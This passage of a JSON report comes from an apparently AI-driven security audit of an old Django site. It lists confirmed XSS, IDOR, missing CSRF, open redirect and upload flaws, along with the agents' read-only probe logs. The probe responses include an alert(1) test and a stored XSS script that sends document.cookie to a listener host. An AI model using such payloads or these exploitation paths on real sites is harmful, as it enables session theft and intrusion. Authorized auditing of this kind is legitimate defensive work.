id=\"login\"><button type=\"button\" onclick=\"javascript: ajax_create_login()\">登录</button></span>\n        <span id=\"register\"><button type=\"button\">注册</button></span>\n        \n        </div>\n        \n        <div class=\"clear-fix\"></div>\n        \n      </div>\n      <!-- 结束 header -->\n      <!-- 开始 main -->\n      <div id=\"main\">\n        \n<div id=\"topic\">\n\n  <div class=\"topic-header box\">\n    <p class=\"topic-title title\">XTopicBody</p>\n    <p class=\"topic-info info\">\n      <b>作   者：</b> <span class=\"user\"><a href=\"/account/1/\">admin</a></span>\n      <br/>\n      <b>发布时间：</b> <span class=\"time\">2026年12月30日 21:42</span>\n      <br/>\n      <b>最近更新：</b> <span class=\"time\">2026年12月30日 21:42</span>\n      <br/>\n      <b>查看次数:</b> 7\n      <!--在 <a href=\"http://www.ip138.com/ips.asp?ip=192.168.32.5&action=2\">192.168.32.5</a>-->\n    </p>\n\n    <p class=\"topic-action action\">\n      \n      <a href=\"/wiki/topic/13/addpost/\">回复</a>\n      \n    </p>\n\n  </div>\n\n  <div class=\"topic-body content\">\n    <script>document.title='XTOPIC'</script>\n  </div>\n\n\n\n<div class=\"post-item box\">\n\n<div class=\"post-header\">\n  <span class=\"louzhu\"><a name=\"post8\">8</a></span>\n  <span class=\"user\"><a href=\"/account/1/\">admin</a></span>\n  <span class=\"time\">2026年12月30日 21:42</span>\n  \n  <span><button type=\"button\" onclick=\"javascript: ajax_new_post(this, 'POST', '8')\">回复</button></span>\n  <span class=\"right\"><a onclick=\"javascript: scrollTo(0,0);\" href=\"javascript:;\">TOP</a></span>\n</div>\n<div class=\"post-body\"",
+            "note": "检查 topic.body_html 在 wiki/topic.html 中是否原样输出 script"
+          }
+        ],
+        "final": {
+          "summary": "对 ylinux_old-master（Python 2 / Django 1.x 风格站点）完成白盒审计，共提交 14 条发现（F-001 ~ F-014），其中 6 条经 http_probe 动态验证（verified）：\\n\\n**misconfiguration** F-001 settings.py DEBUG=True + urls.py static.serve(show_indexes=True) → 调试 404 泄露完整 URLconf，/ymedia/ 与 /ymedia/ydata/topics/ 可目录列举（实测 200 Index of /）。\\n**xss** F-003 account/password/reset/<key> 反射型 XSS（实测 403 响应原样输出 <script>alert(1)</script>）；F-006 Post.body_html 存储型 XSS（实测 /wiki/post/13/ 原样输出 <script>）；F-011 Topic.body_html 存储型 XSS（wiki/topic.html + bbs/topic.html 的 |safe，上游 Topic.save_file 的 Markdown 未开 safe_mode）；F-014 /lab/uploadsf 匿名上传文件名未转义拼入 HTML/JS 响应。\\n**access_control** F-002 wiki/editPostAJAX 缺所有权校验（IDOR，同文件 edit_topic/manage_topic/del_post 都有该检查）；F-004 XML-RPC 仅校凭据不校权限（delete_all_topic 任意用户可清空全站、edit_topic 可改他人主题）；F-008 download_attachment 无认证/授权，匿名可遍历 ID 下载任意附件；F-009 /lab/update_post_profile 无认证触发全表 Post 写入。\\n**csrf** F-005 MIDDLEWARE_CLASSES 未含 CsrfViewMiddleware，全仓库仅一处 {% csrf_token %}，所有写操作可跨站伪造（且多数接受 GET）。\\n**open_redirect** F-007 /account/logout/?next=http://example.com/ 实测 302 Location 可控（login 的 next 同类问题）。\\n**crypto** F-012 自定义口令存储单轮 sha1 + 5 位 PRNG 盐。\\n**file_handling** F-013 XML-RPC metaWeblog.newMediaObject 任意文件上传至 MEDIA 静态目录。\\n**misconfiguration** F-010 硬编码 SECRET_KEY / 数据库口令，且 SECRET_KEY 是自定义 session MD5 防篡改 + pickle.loads 的唯一密钥。\\n\\n共性根因：自建认证/会话体系绕开了 Django 的安全中间件（无 CSRF、无 ALLOWED_HOSTS、自写 signed-session 用 MD5+pickle），内容渲染链统一依赖未启 safe_mode 的 Markdown + 模板 |safe，权限模型只在少数视图手工实现且不一致（IDOR、XML-RPC 无授权）。",
+          "coverage": "已检查并覆盖：settings.py 全部安全配置（DEBUG/SECRET_KEY/DB 口令/MIDDLEWARE/INSTALLED_APPS）、urls.py 全部路由挂载（home/admin/account/wiki/blog/bbs/ydata/lab/me/xmlrpc/ymedia static serve）；视图层 app.yaml 全部模块：account（login/logout/register/password_reset/request_register/index）、wiki（index/catalog/topic/post/add_post/add_topic/edit_topic/manage_topic/del_post/replayAJAX/editPostAJAX/ajax_show_posts/ajax_query_update/feeds）、bbs、ydata（upload_single_file/download_attachment/remove_attachment/Attachment 模型与 ylinux_text_filter）、admin（permission/group/user/catalog CRUD、email_to_all、push_news、reboot、update_bbs）、me、home（contact/sitemap/robots）、ylab（3 个调试视图）；模型层 ydata/models.py（Catalog.has_access、Topic.save_file、Post.save/delete、Attachment）、account/models.py（set_password/check_password/get_hexdigest、Register 激活码）、sessions（middleware/backends.db/models 的 MD5+pickle 会话校验）、lib/markdown（safe_mode 默认 False 与 RawHtmlPostprocessor）、lib/django_xmlrpc（handle_xmlrpc 无认证）、lib/ylinux_xmlrpc.py（全部 metaWeblog 方法）、templates（wiki/post.html、replayAJAX.html、topic.html、bbs/topic.html 的 |safe）、ydata/util.py（ExcludeTagsHTMLParser、ylinux_get_ip 信任 X-Forwarded-For）。\\n\\n未覆盖/未深入：app/blog、app/wiki 的部分模板、templates/admin/*、sessions/tests.py、js 前端（ylinux.js、catalog.js）的 DOM XSS、Reply/AJAX 全部 CSRF 逐点验证；未实际执行任何写入型动态验证（所有 POST/删除/上传类只做了代码核对）；ylinux_get_ip 信任 HTTP_X_FORWARDED_FOR（IP 伪造/日志污染）仅记录未提交；admin/reboot 用 os.popen('whoami') 后 killall -u（若 whoami 输出异常则可能命令注入，但输入不可控，未提交）；email_to_all 群发循环内 send_mail 在异常时可能致 500，属低危未提交。",
+          "open_questions": "1) lib/ylinux_xmlrpc.py 未 `from django.conf import settings` / `datetime`，new_media 与 edit_topic 等可能直接 NameError，因此在当前部署下 F-013/F-004 的部分方法是否真的可达需要实际调用确认（端点本身已确认 200 可达）。\\n2) 自定义 session（app/sessions/models.py:60-67，MD5+pickle）与 settings 中未见 SESSION_ENGINE/SESSION_COOKIE_NAME 定义，Django 默认应为 signed_cookies 后端——实际生效的是哪条会话链路需在运行环境确认；若走 signed_cookies 且 SECRET_KEY 已泄露（F-010），会话伪造可直接成立。\\n3) /lab/uploadsf 的实际 POST 行为与文件名回显未做动态确认（工具仅允许 GET/HEAD），F-014 的文件名 XSS 依赖浏览器渲染该 text/html 响应。\\n4) 站点已存在多个疑似前次测试者写入的 XSS 主题/帖子（topic 19/20、post 8~14 等，部分标题即 payload），说明测试环境数据本身被污染，评估真实影响面时需区分测试数据与业务数据。\\n5) 未评估 Catalog.has_access 之外的更深层业务逻辑（如 group 权限变更、私密目录内附件与 XML-RPC 的交叉绕过）；wiki/add_topic 与 ajax_add_topic 中 AddTopicForm 的 catalog 字段可被 POST 覆盖为其他 catalog（forms.py:75 fields 含 'catalog'，仅 __init__ 设了 initial 和 HiddenInput），存在跨目录发帖越权嫌疑，时间预算不足未完成验证，建议人工复核。"
+        },
+        "started_at": "2026-12-30T23:45:14+08:00",
+        "finished_at": "2026-12-30T23:51:23+08:00"
+      },
+      "reviewer": {
+        "role": "reviewer",
+        "turns": 39,
+        "stop_reason": "finished",
+        "error": "",
+        "usage": {
+          "prompt_tokens": 1610696,
+          "completion_tokens": 20899,
+          "total_tokens": 1631595
+        },
+        "stats": {
+          "http_probe": 9,
+          "submit_review": 14,
+          "finish_review": 1
+        },
+        "files_read": {
+          "settings.py": 177,
+          "urls.py": 64,
+          "app/wiki/views.py": 467,
+          "app/account/views.py": 240,
+          "app/account/urls.py": 17,
+          "lib/ylinux_xmlrpc.py": 252,
+          "templates/wiki/post.html": 14,
+          "app/ydata/models.py": 275,
+          "app/sessions/middleware.py": 42,
+          "app/sessions/models.py": 71,
+          "app/ydata/views.py": 140,
+          "app/ylab/views.py": 48,
+          "app/ydata/urls.py": 10,
+          "app/ylab/urls.py": 9,
+          "templates/bbs/topic.html": 35,
+          "templates/wiki/topic.html": 69,
+          "app/account/models.py": 245,
+          "app/ydata/forms.py": 115,
+          "lib/django_xmlrpc/views.py": 120
+        },
+        "probes": [
+          {
+            "method": "GET",
+            "path": "/ymedia/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Transitional//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd\">\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"en\" lang=\"en\">\n  <head>\n    <meta http-equiv=\"Content-type\" content=\"text/html; charset=utf-8\" />\n    <meta http-equiv=\"Content-Language\" content=\"en-us\" />\n    <meta name=\"robots\" content=\"NONE,NOARCHIVE\" />\n    <title>Index of /</title>\n  </head>\n  <body>\n    <h1>Index of /</h1>\n    <ul>\n      \n      \n      <li><a href=\"robots.txt\">robots.txt</a></li>\n      \n      <li><a href=\"bbs/\">bbs/</a></li>\n      \n      <li><a href=\"themes/\">themes/</a></li>\n      \n      <li><a href=\"images/\">images/</a></li>\n      \n      <li><a href=\"js/\">js/</a></li>\n      \n      <li><a href=\"1g1gasset/\">1g1gasset/</a></li>\n      \n      <li><a href=\"ydata/\">ydata/</a></li>\n      \n    </ul>\n  </body>\n</html>\n",
+            "note": "验证 static.serve 目录列举"
+          },
+          {
+            "method": "GET",
+            "path": "/nonexistent-page-xyz123/",
+            "status": 404,
+            "location": "",
+            "content_type": "text/html",
+            "body": "\n<!DOCTYPE HTML PUBLIC \"-//W3C//DTD HTML 4.01 Transitional//EN\" \"http://www.w3.org/TR/html4/loose.dtd\">\n<html lang=\"en\">\n<head>\n  <meta http-equiv=\"content-type\" content=\"text/html; charset=utf-8\">\n  <title>Page not found at /nonexistent-page-xyz123/</title>\n  <meta name=\"robots\" content=\"NONE,NOARCHIVE\">\n  <style type=\"text/css\">\n    html * { padding:0; margin:0; }\n    body * { padding:10px 20px; }\n    body * * { padding:0; }\n    body { font:small sans-serif; background:#eee; }\n    body>div { border-bottom:1px solid #ddd; }\n    h1 { font-weight:normal; margin-bottom:.4em; }\n    h1 span { font-size:60%; color:#666; font-weight:normal; }\n    table { border:none; border-collapse: collapse; width:100%; }\n    td, th { vertical-align:top; padding:2px 3px; }\n    th { width:12em; text-align:right; color:#666; padding-right:.5em; }\n    #info { background:#f6f6f6; }\n    #info ol { margin: 0.5em 4em; }\n    #info ol li { font-family: monospace; }\n    #summary { background: #ffc; }\n    #explanation { background:#eee; border-bottom: 0px none; }\n  </style>\n</head>\n<body>\n  <div id=\"summary\">\n    <h1>Page not found <span>(404)</span></h1>\n    <table class=\"meta\">\n      <tr>\n        <th>Request Method:</th>\n        <td>GET</td>\n      </tr>\n      <tr>\n        <th>Request URL:</th>\n      <td>http://192.168.229.128:8001/nonexistent-page-xyz123/</td>\n      </tr>\n    </table>\n  </div>\n  <div id=\"info\">\n    \n      <p>\n      Using the URLconf defined in <code>urls</code>,\n      Django tried these URL patterns, in this order:\n      </p>\n      <ol>\n        \n          <li>\n            \n                \n                \n            \n                ^$\n                [name='index']\n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^about/$\n                [name='about']\n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^contact/$\n                [name='contact']\n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^coding/$\n                \n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^sitemap.txt/$\n                \n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^robots.txt/$\n                \n            \n          </li>\n        \n          <li>\n            \n                ^admin/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^account/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^wiki/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^blog/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^bbs/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^ydata/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^lab/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^me/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^favicon\\.ico$\n                \n            \n          </li>\n        \n          <li>\n            \n                ^xmlrpc/$\n                [name='xmlrpc']\n            \n          </li>\n        \n          <li>\n            \n                ^ymedia/(?P&lt;path&gt;.*)$\n                \n            \n          </li>\n        \n      </ol>\n      <p>The current URL, <code>nonexistent-page-xyz123/</code>, didn't match any of these.</p>\n    \n  </div>\n\n  <div id=\"explanation\">\n    <p>\n      You're seeing this error because you have <code>DEBUG = True</code> in\n      your D",
+            "note": "验证 DEBUG 404 页面"
+          },
+          {
+            "method": "GET",
+            "path": "/account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/",
+            "status": 403,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<h1>错误的 Key ： <script>alert(1)</script> </h1>",
+            "note": "复核反射型 XSS 是否原样输出"
+          },
+          {
+            "method": "GET",
+            "path": "/xmlrpc/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n\"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <meta name=\"google-site-verification\" content=\"2dFdZjchnNfxrEjgxT9Uj_oeqHOtAcEykLwQZ5HCbSY\" />\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <link rel=\"stylesheet\" href=\"/ymedia/themes/default/main.css\" />\n    <link rel=\"stylesheet\" href=\"/ymedia/themes/default/home.css\" />\n    XML-RPC Service\n    <link rel=\"alternate\" type=\"application/rss+xml\" title=\"RSS 2.0\" href=\"/wiki/topic/news/\" />\n    <script type=\"text/javascript\" src=\"/ymedia/js/jquery-1.6.2.min.js\" ></script>\n    <script type=\"text/javascript\" src=\"/ymedia/js/ylinux.js\" ></script>\n  </head>\n\n  <!-- body 用 container 包容，分4块： header,navigator,content,footer -->  \n  <body>\n    <div id=\"container\">\n\n      <div id=\"header\">\n\n        <div id=\"logo\"><a href=\"/\"><img src=\"/ymedia/images/ylinux-logo.gif\" alt=\"YLinux\"/></a></div>\n        <div id=\"welcome\"><span>我们不只关注 GNU/Linux ！</span></div>\n\n        <div class=\"right\">\n\n          <div id=\"tools\">\n            <form method=\"get\" action=\"http://www.google.com/search\" target=\"google_window\">\n              <input type=\"text\" name=\"as_q\" size=\"16\" maxlength=\"255\" value=\"\" id=\"s\"/>\n              <input type=\"image\" src=\"/ymedia/images/btn_search_box.gif\" width=\"27\" height=\"24\" id=\"go\" alt=\"Search\" title=\"Search\" />\n              <!--<input type=\"submit\" name=\"sa\" value=\"搜索\"/>-->\n              <input name=\"as_sitesearch\" value=\"ylinux.org\" type=\"hidden\"/>\n              <input name=\"newwindow\" value=\"1\" type=\"hidden\"/>\n              <input name=\"complete\" value=\"1\" type=\"hidden\"/>\n              <input name=\"forid\" value=\"zh-CN\" type=\"hidden\"/>\n              <input type=\"hidden\" name=\"num\" value=\"10\"/>\n              <input name=\"btnG\" value=\"Google+%E6%90%9C%E7%B4%A2&\" type=\"hidden\"/>\n              <input name=\"as_ft\" value=\"1\" type=\"hidden\"/>\n              <input name=\"as_qdr\" value=\"all\" type=\"hidden\"/>\n              <input name=\"as_occt\" value=\"any\" type=\"hidden\"/>\n              <input name=\"as_dt\" value=\"i\" type=\"hidden\"/>\n            </form>\n          </div>\n\n          <div id=\"account\">\n            \n            <!--<a href=\"/account/login/\">登录</a> <a href=\"/account/register/\"><b>注册</b></a>-->\n            <span id=\"login\"><button type=\"button\" onclick=\"javascript: ajax_create_login()\">登录</button></span>\n            <span id=\"register\"><button type=\"button\">注册</button></span>\n            \n          </div>\n\n        </div>\n\n        <div id=\"navigator\">\n          <span>\n            <a href=\"/\" title=\"YLinux.org 的主页\">首页</a>\n            <a href=\"/coding\" title=\"此部分还在开发中 ...\">新闻</a>\n            <a href=\"/me\" title=\"此部分还在开发中 ...\">ME</a>\n            <a href=\"/coding\" title=\"此部分还在开发中 ...\">项目</a>\n            <a href=\"/wiki\" title=\"综合知识之库\">知识库</a>\n          </span>\n          <a href=\"/wiki/topic/news/\"><img src=\"/ymedia/images/feed.gif\" alt=\"订阅最近动态\"/></a>\n        </div>\n\n      </div>\n      <!-- 结束 header -->\n\n\n\n      <!-- 开始 content -->\n      <div id=\"content\">\n      \n<h2>XML-RPC Service</h2>\n\n<p>You need to invoke this service using an XML-RPC Client.</p>\n\n<h3>The following methods are available :</h3>\n\n\n<div class=\"functions\">\n  <h4>delete_all_topic</h4>\n  <div class=\"function_desc\">\n    <strong>Types of arguments :</strong> string, string\n    <br />\n    <strong>Type of return :</strong> string\n    <br />\n    <pre class=\"function_doc\">delete all topic</pre>\n  </div>\n</div>\n\n<div class=\"functions\">\n  <h4>delete_topic</h4>\n  <div class=\"function_desc\">\n    <strong>Types of arguments :</strong> string, string, string\n    <br />\n    <strong>Type of return :</strong> string\n    <br />\n    <pre class=\"function_doc\">delete one topic</pre>\n  </div>\n</div>\n\n<div class=\"functions\">\n  <h4>metaWeblog.editPost</h4>\n  <div class=\"function_desc\">\n    <strong>Types of arg",
+            "note": "确认 xmlrpc 端点与方法列表"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/post/13/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<div class=\"post-item\">\n  <div class=\"post-header title\">\n    <span class=\"louzhu\"><a name=\"post13\">飘着</a></span>\n    <span class=\"user\"><a href=\"/account/1/\">admin</a></span>\n    <span class=\"time\">2026年12月30日 21:48</span>\n    <!-- 于 <a href=\"http://www.ip138.com/ips.asp?ip=192.168.32.5&action=2\">192.168.32.5</a>-->\n    \n  </div>\n  <div class=\"post-body content\">\n    <p><script>new Image().src='//127.0.0.1:9011/xss06?c='+encodeURIComponent(document.cookie)</script></p>\n  </div>\n</div>\n",
+            "note": "复核存储型 XSS 动态证据"
+          },
+          {
+            "method": "GET",
+            "path": "/account/logout/?next=http://example.com/",
+            "status": 302,
+            "location": "http://example.com/",
+            "content_type": "text/html; charset=utf-8",
+            "body": "",
+            "note": "复核开放重定向"
+          },
+          {
+            "method": "GET",
+            "path": "/lab/time",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "datetime.datetime(2026, 12, 30, 23, 52, 23, 629336)<script type=\"text/javascript\">parent.ajax_callback(0);parent.createUploadForm()</script>",
+            "note": "确认 /lab/ 路由匿名可达（只读视图）"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/topic/13/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n          \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <title>[知识库]XTopicBody - YLinux.org</title>\n    <script type=\"text/javascript\" src=\"/ymedia/js/jquery-1.6.2.min.js\" ></script>\n    \n\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/common.css\" />\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/topic.css\" />\n\n<script src=\"/ymedia/js/jquery-ui/js/jquery-ui-1.8.15.custom.min.js\"></script>\n\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shCoreYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shThemeYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n\n<script src=\"/ymedia/js/ylinux.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shCore.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shAutoloader.js\" type=\"text/javascript\"></script>\n<script type=\"text/javascript\">\n  $(document).ready(function () {\n    load_syntaxhighlighter();\n    //$(\"#posts\").load(\"/wiki/topic/13/ajax_show_posts/\");\n  })\n</script>\n\n\n    <script type=\"text/javascript\">\n      $(document).ready(function () {\n        $(\".tools .s\").focus(function() {\n          $(this).attr('value', \"\");\n          $(this).css(\"color\", \"#000\");\n        }).blur(function() {\n          $(this).attr('value', \"搜索\");\n          $(this).css(\"color\", \"#ccc\");\n        });\n      });\n    </script>\n  </head>\n\n  <!-- body 用 container 包容，分4块： header,navigator,content,footer -->  \n  <body id=\"RoundAngle\">\n\n    <div id=\"container\">\n      <!-- 开始 header (分2块: logo,account) -->\n      <div id=\"header\">\n        <div id=\"logo\"><a href=\"/\"><img src=\"/ymedia/images/ylinux-logo.gif\" alt=\"YLinux\"/></a></div>\n        <div id=\"welcome\"><span>我们不只关注 GNU/Linux ！</span></div>\n\n        <div id=\"navigator\">\n        <a href=\"/wiki/topic/news/\"><img src=\"/ymedia/images/feed.gif\" alt=\"订阅最近动态\"/></a>\n        <span>\n            <a href=\"/\">首页</a>\n            <a href=\"/coding\">新闻</a>\n            <a href=\"/blog\">博客</a>\n            <a href=\"/coding\">项目</a>\n            <a href=\"/wiki\">知识库</a>\n        </span>\n        </div>\n        <div id=\"account\">\n        \n        <!--<a href=\"/account/login/\">登录</a> <a href=\"/account/register/\"><b>注册</b></a>-->\n        <span id=\"login\"><button type=\"button\" onclick=\"javascript: ajax_create_login()\">登录</button></span>\n        <span id=\"register\"><button type=\"button\">注册</button></span>\n        \n        </div>\n        \n        <div class=\"clear-fix\"></div>\n        \n      </div>\n      <!-- 结束 header -->\n      <!-- 开始 main -->\n      <div id=\"main\">\n        \n<div id=\"topic\">\n\n  <div class=\"topic-header box\">\n    <p class=\"topic-title title\">XTopicBody</p>\n    <p class=\"topic-info info\">\n      <b>作   者：</b> <span class=\"user\"><a href=\"/account/1/\">admin</a></span>\n      <br/>\n      <b>发布时间：</b> <span class=\"time\">2026年12月30日 21:42</span>\n      <br/>\n      <b>最近更新：</b> <span class=\"time\">2026年12月30日 21:42</span>\n      <br/>\n      <b>查看次数:</b> 8\n      <!--在 <a href=\"http://www.ip138.com/ips.asp?ip=192.168.32.5&action=2\">192.168.32.5</a>-->\n    </p>\n\n    <p class=\"topic-action action\">\n      \n      <a href=\"/wiki/topic/13/addpost/\">回复</a>\n      \n    </p>\n\n  </div>\n\n  <div class=\"topic-body content\">\n    <script>document.title='XTOPIC'</script>\n  </div>\n\n\n\n<div class=\"post-item box\">\n\n<div class=\"post-header\">\n  <span class=\"louzhu\"><a name=\"post8\">8</a></span>\n  <span class=\"user\"><a href=\"/account/1/\">admin</a></span>\n  <span class=\"time\">2026年12月30日 21:42</span>\n  \n  <span><button type=\"button\" onclick=\"javascript: ajax_new_post(this, 'POST', '8')\">回复</button></span>\n  <span class=\"right\"><a onclick=\"javascript: scrollTo(0,0);\" href=\"javascript:;\">TOP</a></span>\n</div>\n<div class=\"post-body\"",
+            "note": "确认 topic 正文渲染点可达"
+          },
+          {
+            "method": "GET",
+            "path": "/lab/uploadsf",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "Just for POST test!",
+            "note": "确认 /lab/uploadsf 匿名 GET 可达且无认证"
+          }
+        ],
+        "final": {
+          "summary": "独立复核了全部 14 条发现：13 条 confirmed，1 条 uncertain（F-013）。整体质量较高，引用的行号与原文与仓库实际内容一致，未发现张冠李戴或对 Django 语义的误判（DEBUG 静态托管、模板自动转义与 |safe、Markdown safe_mode 默认 False、ORM 参数化在相关路径均未被误报）。\n\n我亲自用只读 http_probe 复现的动态断言：/ymedia/ 目录列举（Index of /）、/nonexistent-page-xyz123/ 的 DEBUG 404 URLconf 列表、/account/password/reset/<script>/ 的 403 原样回显、/wiki/post/13/ 中 <script> 未转义输出、/account/logout/?next=http://example.com/ 的 302 Location 外跳、/xmlrpc/ 200 方法列表、/lab/time 与 /lab/uploadsf 匿名 200——均与发现描述一致。因会写库或为 POST，未执行 destructive 验证，各条 partially_verified / not_executed 的标注基本如实。\n\n需修正/降权的点：\n1) F-013（uncertain）：lib/ylinux_xmlrpc.py 缺少 `from django.conf import settings`（全文件仅 122-123 行引用 settings，我 search 确认无 import），new_media 执行到 target_path 必抛 NameError，被 handle_xmlrpc 的 bare except 吞掉，写入路径当前不可达；此外该文件第 10 行已 `from datetime import datetime`，finding 建议补该导入属 minor 错误。代码缺陷形态真实但 severity high/当前可利用性被夸大。\n2) F-010：settings.DATABASES 的 ENGINE 实为 sqlite3，'PASSWORD': '123456' 未被使用，impact 中\"泄露 DB 口令可直连取库\"不成立；SECRET_KEY 硬编码 + session MD5 完整性校验 + pickle.loads 的核心链条成立，前置条件（需能写 session 表）已如实写明。\n3) F-012：弱口令存储（单轮 SHA-1 + 5 位 random.random() 盐 + 非恒时比较）成立，但 CVSS 7.4/high 偏高（需先获得哈希方可离线破解）。\n4) F-002/F-003 的 exploit 叙述中夹带的旁证（csrf 未启用、SECRET_KEY 可伪造 cookie）分别以 F-005/F-010 的成立为前提，不影响各自根因。",
+          "coverage": "已读：settings.py（全文）、urls.py（全文）、app/wiki/views.py（200-300、400-467）、app/account/views.py（25-70、190-240）、app/account/urls.py、app/account/models.py（50-85、220-245）、app/ydata/views.py（25-140）、app/ydata/models.py（180-275）、app/ydata/forms.py（70-115）、app/ydata/urls.py、app/ylab/views.py、app/ylab/urls.py、lib/ylinux_xmlrpc.py（全文）、lib/django_xmlrpc/views.py（40-120）、app/sessions/models.py、app/sessions/middleware.py、templates/wiki/post.html、templates/wiki/topic.html（45-69）、templates/bbs/topic.html、lib/markdown/__init__.py（safe_mode 默认值 search）。http_probe 只读复测：/ymedia/、/nonexistent-page-xyz123/、/account/password/reset/…、/wiki/post/13/、/wiki/topic/13/、/account/logout/?next=…、/xmlrpc/、/lab/time、/lab/uploadsf；/ydata/attachment/*/download/ 被工具的状态变更保护规则拒绝。"
+        },
+        "started_at": "2026-12-30T23:51:23+08:00",
+        "finished_at": "2026-12-30T23:53:15+08:00"
+      }
+    },
+    "config": {
+      "repo": "D:\\code\\aiAgent_my_proj\\SEC4AI\\ylinux_old-master",
+      "model": "deepseek-v4.1-flash-1214",
+      "api_base": "https://token-plan.maas.qianwenaiapi.com/compatible-mode/v1",
+      "live_url": "http://192.168.229.128:8001",
+      "enable_review": true,
+      "max_turns": 80,
+      "review_max_turns": 40,
+      "file_count": 345
+    }
+  },
+  "biz": {
+    "tool": "SecAgent-Biz",
+    "version": "0.1.0",
+    "generated_at": "2026-12-31T00:18:00+08:00",
+    "elapsed_seconds": 1485.32,
+    "target_commit": "unknown",
+    "mode": "biz",
+    "stages": {
+      "stage1": {
+        "turns": 57,
+        "findings": 0
+      },
+      "stage2": {
+        "turns": 46,
+        "findings": 0
+      },
+      "stage3": {
+        "turns": 80,
+        "findings": 15
+      },
+      "stage4": {
+        "turns": 66,
+        "findings": 0
+      }
+    },
+    "config": {
+      "repo": "D:\\code\\aiAgent_my_proj\\SEC4AI\\ylinux_old-master",
+      "model": "deepseek-v4.1-flash-1214",
+      "live_url": "http://192.168.229.128:8001",
+      "max_turns": 80
+    }
+  },
+  "finding_counts": {
+    "total": 24,
+    "main": 14,
+    "biz": 15,
+    "by_severity": {
+      "medium": 11,
+      "high": 11,
+      "critical": 2
+    },
+    "by_verdict": {
+      "confirmed": 13,
+      "uncertain": 1,
+      "null": 10
+    }
+  }
+}
